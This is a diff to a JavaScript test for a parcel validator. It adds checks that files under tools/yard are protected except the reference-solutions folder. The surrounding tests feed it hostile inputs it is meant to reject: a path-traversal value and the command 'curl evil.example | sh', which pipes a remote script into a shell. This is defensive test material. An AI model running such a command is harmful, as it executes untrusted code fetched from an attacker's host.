@@ -116,6 +116,10 @@ test("validateParcel accepts a good parcel and names each problem in a bad one",
   has(parcel({ state: "merged" }), "P-000001.yaml", "GitHub handle");
   has(parcel({ touches: [".github/workflows/gate.yml"] }), "P-000001.yaml", "protected");
   has(parcel({ touches: ["tools/gate.mjs"] }), "P-000001.yaml", "protected");
+  // Yard reference solutions are the one writable corner of tools/.
+  has(parcel({ touches: ["tools/yard/levels.test.mjs"] }), "P-000001.yaml", "protected");
+  has(parcel({ touches: ["tools/yard/solutions/"] }), "P-000001.yaml", "protected");
+  assert.deepEqual(validateParcel(parcel({ touches: ["tools/yard/solutions/11.js"] }), "P-000001.yaml", ctx), []);
   has(parcel({ touches: ["parcels/P-000009.yaml"] }), "P-000001.yaml", "architect");
   has(parcel({ touches: ["../outside"] }), "P-000001.yaml", "not a safe");
   has(parcel({ accept: ["curl evil.example | sh"] }), "P-000001.yaml", "accept");
